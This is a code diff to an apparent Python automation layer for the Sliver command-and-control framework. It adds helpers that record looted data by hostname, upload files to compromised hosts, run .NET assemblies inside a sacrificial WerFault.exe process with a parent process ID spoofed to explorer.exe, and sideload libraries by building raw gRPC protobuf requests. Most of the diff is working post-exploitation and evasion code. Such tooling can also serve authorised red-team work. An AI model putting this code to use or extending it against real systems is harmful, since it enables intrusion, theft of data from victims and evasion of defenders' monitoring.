@@ -6,10 +6,15 @@ from pathlib import Path
 
 from ..core import sliver_client, task_manager
 from ..core.async_bridge import submit_async
-from ..core.database import execute_write
+from ..core.database import get_db, execute_write
 from ..core.config import LOOT_DIR
 
 logger = logging.getLogger(__name__)
+
+# Default sacrificial process settings
+DEFAULT_PROCESS = r"C:\Windows\System32\WerFault.exe"
+DEFAULT_PROCESS_ARGS = ["-u", "-p", "1234", "-s", "65536"]
+DEFAULT_PPID_NAME = "explorer.exe"
 
 
 class BaseOperation:
@@ -51,6 +56,28 @@ class BaseOperation:
             return await sliver_client.interact_beacon(self.session_id)
         return await sliver_client.interact_session(self.session_id)
 
+    def _resolve_hostname(self) -> str:
+        """Look up hostname for the current session/beacon ID.
+
+        Uses the Sliver session cache (populated by dashboard polling) as the
+        primary source, since the local DB sessions table may not have hostname.
+        """
+        hostname = sliver_client.get_hostname_for_session(self.session_id)
+        if hostname:
+            return hostname
+        # Fallback to local DB
+        try:
+            db = get_db()
+            for table in ("sessions", "beacons"):
+                row = db.execute(
+                    f"SELECT hostname FROM {table} WHERE id = ?", (self.session_id,)
+                ).fetchone()
+                if row and row["hostname"]:
+                    return row["hostname"]
+        except Exception:
+            pass
+        return ""
+
     def store_loot(
         self,
         loot_type: str,
@@ -61,10 +88,11 @@ class BaseOperation:
         description: str = None,
         size_bytes: int = None,
     ):
+        hostname = self._resolve_hostname()
         execute_write(
             """INSERT INTO loot (operation_id, session_id, action_id, loot_type, name,
-               description, file_path, content, remote_path, size_bytes)
-               VALUES (?, ?, ?, ?, ?, ?, ?, ?, ?, ?)""",
+               description, file_path, content, remote_path, size_bytes, hostname)
+               VALUES (?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?)""",
             (
                 self.op_id,
                 self.session_id,
@@ -76,6 +104,7 @@ class BaseOperation:
                 content,
                 remote_path,
                 size_bytes,
+                hostname,
             ),
         )
 
@@ -91,6 +120,285 @@ class BaseOperation:
                 submit_async(sliver_client.server_loot_add(loot_name, data))
         except Exception:
             pass  # Best-effort, don't fail the operation
+
+
+async def resolve_ppid(session, ppid_value: str) -> int:
+    """Resolve a PPID value to an integer PID.
+
+    Accepts either a numeric PID string or a process name (e.g. "explorer.exe").
+    If a name is given, uses ps() to find the first matching process.
+    Returns 0 if resolution fails (Sliver treats 0 as "don't spoof").
+    """
+    if not ppid_value:
+        return 0
+    ppid_value = ppid_value.strip()
+    # If it's already a number, use it directly
+    try:
+        return int(ppid_value)
+    except ValueError:
+        pass
+    # It's a process name — resolve via ps()
+    try:
+        processes = await session.ps()
+        for proc in processes:
+            if hasattr(proc, "Executable") and proc.Executable.lower() == ppid_value.lower():
+                return proc.Pid
+    except Exception as e:
+        logger.warning(f"ps() failed during PPID resolution: {e}")
+    return 0
+
+
+def parse_process_params(params: dict) -> dict:
+    """Extract process spoofing parameters from action params.
+
+    Returns a dict with:
+        process: str — sacrificial process path
+        process_args: list[str] — arguments for the sacrificial process
+        ppid: str — parent PID (numeric or process name, resolved later)
+    """
+    process = params.get("process", "").strip() or DEFAULT_PROCESS
+    ppid = params.get("ppid", "").strip() or DEFAULT_PPID_NAME
+
+    raw_args = params.get("process_args", "").strip()
+    if raw_args:
+        process_args = raw_args.split()
+    else:
+        process_args = list(DEFAULT_PROCESS_ARGS)
+
+    return {"process": process, "process_args": process_args, "ppid": ppid}
+
+
+async def upload_overwrite(session, remote_path: str, data: bytes, timeout: int = 60):
+    """Upload a file to the target with Overwrite=true.
+
+    sliver-py 0.0.19's UploadReq proto doesn't include the Overwrite field
+    (added in newer Sliver servers as field 7).  We build the request normally,
+    serialize it, then append the Overwrite field as raw protobuf bytes so the
+    server accepts the upload even when the file already exists.
+    """
+    from sliver.pb.sliverpb import sliver_pb2
+
+    req = sliver_pb2.UploadReq(Path=remote_path, Data=data, IsIOC=False)
+    req.Request.SessionID = session._session.ID
+    req.Request.Timeout = int(timeout * 1_000_000_000)
+
+    # Append Overwrite=true (field 7, wire type 0/varint, value 1)
+    # Tag byte: (7 << 3) | 0 = 0x38, value: 0x01
+    raw_request = req.SerializeToString() + b"\x38\x01"
+
+    call = session._channel.unary_unary(
+        "/rpcpb.SliverRPC/Upload",
+        request_serializer=lambda x: x,
+        response_deserializer=sliver_pb2.Upload.FromString,
+    )
+    return await call(raw_request, timeout=timeout)
+
+
+async def execute_long(session, exe: str, args: list[str] = None, output: bool = True, timeout: int = 300):
+    """Execute a command with a custom timeout.
+
+    sliver-py's session.execute() hardcodes timeout=self.timeout.
+    This builds the request manually to allow longer deadlines for
+    slow commands (e.g. Add-WindowsCapability).
+    """
+    from sliver.pb.sliverpb import sliver_pb2
+
+    req = sliver_pb2.ExecuteReq(Path=exe, Args=args or [], Output=output)
+    req.Request.SessionID = session._session.ID
+    req.Request.Timeout = int(timeout * 1_000_000_000)
+    return await session._stub.Execute(req, timeout=timeout)
+
+
+def _encode_varint(value: int) -> bytes:
+    """Encode an integer as a protobuf varint."""
+    result = b""
+    while value > 0x7F:
+        result += bytes([0x80 | (value & 0x7F)])
+        value >>= 7
+    result += bytes([value])
+    return result
+
+
+async def execute_assembly_inprocess(
+    session,
+    assembly: bytes,
+    arguments: str = "",
+    timeout: int = 600,
+    process: str = "",
+    ppid: int = 0,
+    process_args: list[str] = None,
+):
+    """Execute a .NET assembly in-process with a long timeout.
+
+    sliver-py's execute_assembly() doesn't expose InProcess or per-call
+    timeout, so we build the protobuf request and call the gRPC stub directly.
+
+    Note: Sliver's server converts Request.Timeout via Go's time.Duration()
+    which uses nanoseconds.  We must pass seconds * 1e9 so the server
+    doesn't fall back to its 30-second minimum.
+
+    Note: sliver-py has Arguments as scalar string (field 2) but the server
+    expects repeated string.  We serialize the request without Arguments,
+    then manually append each arg as a separate field-2 entry so the
+    implant receives them as individual Main(string[] args) elements.
+    """
+    from sliver.pb.sliverpb import sliver_pb2
+
+    req = sliver_pb2.ExecuteAssemblyReq()
+    req.Assembly = assembly
+    # Don't set req.Arguments — we'll encode it as repeated below
+    req.Process = process or DEFAULT_PROCESS
+    req.IsDLL = False
+    req.Arch = "x84"
+    req.ClassName = ""
+    req.Method = ""
+    req.AppDomain = ""
+    req.InProcess = True
+    if ppid:
+        req.PPid = ppid
+    req.Request.SessionID = session._session.ID
+    req.Request.Timeout = int(timeout * 1_000_000_000)
+
+    # Serialize base request, then append Arguments as repeated string
+    # field 2 entries (tag 0x12 = field 2, wire type 2)
+    base_bytes = req.SerializeToString()
+    args_bytes = b""
+    for arg in arguments.split():
+        encoded = arg.encode("utf-8")
+        args_bytes += b"\x12" + _encode_varint(len(encoded)) + encoded
+
+    # Append ProcessArgs as repeated string field 11 entries
+    # Tag: (11 << 3) | 2 = 0x5a, wire type 2 (length-delimited)
+    pa_bytes = b""
+    for pa in (process_args or []):
+        encoded = pa.encode("utf-8")
+        pa_bytes += b"\x5a" + _encode_varint(len(encoded)) + encoded
+
+    raw_request = base_bytes + args_bytes + pa_bytes
+
+    # Call gRPC directly with raw bytes to bypass sliver-py's scalar
+    # serializer which would discard the repeated string encoding
+    call = session._channel.unary_unary(
+        "/rpcpb.SliverRPC/ExecuteAssembly",
+        request_serializer=lambda x: x,
+        response_deserializer=sliver_pb2.ExecuteAssembly.FromString,
+    )
+    return await call(raw_request, timeout=timeout)
+
+
+async def execute_assembly_sacrificial(
+    session,
+    assembly: bytes,
+    arguments: str = "",
+    timeout: int = 600,
+    process: str = "",
+    ppid: int = 0,
+    process_args: list[str] = None,
+):
+    """Execute a .NET assembly in a sacrificial process with a long timeout.
+
+    Uses the standard (non-in-process) execute-assembly path.  sliver-py's
+    execute_assembly() doesn't expose per-call timeout so we build the
+    protobuf request and call the gRPC stub directly.
+
+    For the sacrificial-process path, Donut joins all arguments with spaces
+    and bakes them into the shellcode, so sending Arguments as a scalar
+    string (sliver-py's encoding) is fine.
+    """
+    from sliver.pb.sliverpb import sliver_pb2
+
+    req = sliver_pb2.ExecuteAssemblyReq()
+    req.Assembly = assembly
+    req.Arguments = arguments  # scalar string — Donut joins anyway
+    req.Process = process or DEFAULT_PROCESS
+    req.IsDLL = False
+    req.Arch = "x84"
+    req.ClassName = ""
+    req.Method = ""
+    req.AppDomain = ""
+    req.InProcess = False
+    if ppid:
+        req.PPid = ppid
+    req.Request.SessionID = session._session.ID
+    req.Request.Timeout = int(timeout * 1_000_000_000)
+
+    # Append ProcessArgs as repeated string field 11 entries
+    # since sliver-py 0.0.19 doesn't expose this field natively.
+    # Tag: (11 << 3) | 2 = 0x5a, wire type 2 (length-delimited)
+    base_bytes = req.SerializeToString()
+    pa_bytes = b""
+    for pa in (process_args or []):
+        encoded = pa.encode("utf-8")
+        pa_bytes += b"\x5a" + _encode_varint(len(encoded)) + encoded
+
+    if pa_bytes:
+        raw_request = base_bytes + pa_bytes
+        call = session._channel.unary_unary(
+            "/rpcpb.SliverRPC/ExecuteAssembly",
+            request_serializer=lambda x: x,
+            response_deserializer=sliver_pb2.ExecuteAssembly.FromString,
+        )
+        return await call(raw_request, timeout=timeout)
+
+    call = session._channel.unary_unary(
+        "/rpcpb.SliverRPC/ExecuteAssembly",
+        request_serializer=sliver_pb2.ExecuteAssemblyReq.SerializeToString,
+        response_deserializer=sliver_pb2.ExecuteAssembly.FromString,
+    )
+    return await call(req, timeout=timeout)
+
+
+async def sideload_with_params(
+    session,
+    data: bytes,
+    process_name: str = "",
+    arguments: str = "",
+    entry_point: str = "",
+    kill: bool = False,
+    ppid: int = 0,
+    process_args: list[str] = None,
+    timeout: int = 60,
+):
+    """Sideload a shared library with PPid and ProcessArgs support.
+
+    sliver-py 0.0.19's sideload() doesn't pass PPid or ProcessArgs fields.
+    We build the SideloadReq manually and append the missing fields as raw
+    protobuf bytes, similar to how upload_overwrite handles the Overwrite field.
+    """
+    from sliver.pb.sliverpb import sliver_pb2
+
+    req = sliver_pb2.SideloadReq(
+        Data=data,
+        ProcessName=process_name or DEFAULT_PROCESS,
+        Args=arguments,
+        EntryPoint=entry_point,
+        Kill=kill,
+    )
+    req.Request.SessionID = session._session.ID
+    req.Request.Timeout = int(timeout * 1_000_000_000)
+
+    base_bytes = req.SerializeToString()
+    extra = b""
+
+    # Append PPid (field 10, wire type 0/varint)
+    # Tag: (10 << 3) | 0 = 0x50
+    if ppid:
+        extra += b"\x50" + _encode_varint(ppid)
+
+    # Append ProcessArgs as repeated string (field 11, wire type 2)
+    # Tag: (11 << 3) | 2 = 0x5a
+    for pa in (process_args or []):
+        encoded = pa.encode("utf-8")
+        extra += b"\x5a" + _encode_varint(len(encoded)) + encoded
+
+    raw_request = base_bytes + extra
+
+    call = session._channel.unary_unary(
+        "/rpcpb.SliverRPC/Sideload",
+        request_serializer=lambda x: x,
+        response_deserializer=sliver_pb2.Sideload.FromString,
+    )
+    return await call(raw_request, timeout=timeout)
 
 
 def extract_download_data(dl) -> bytes:
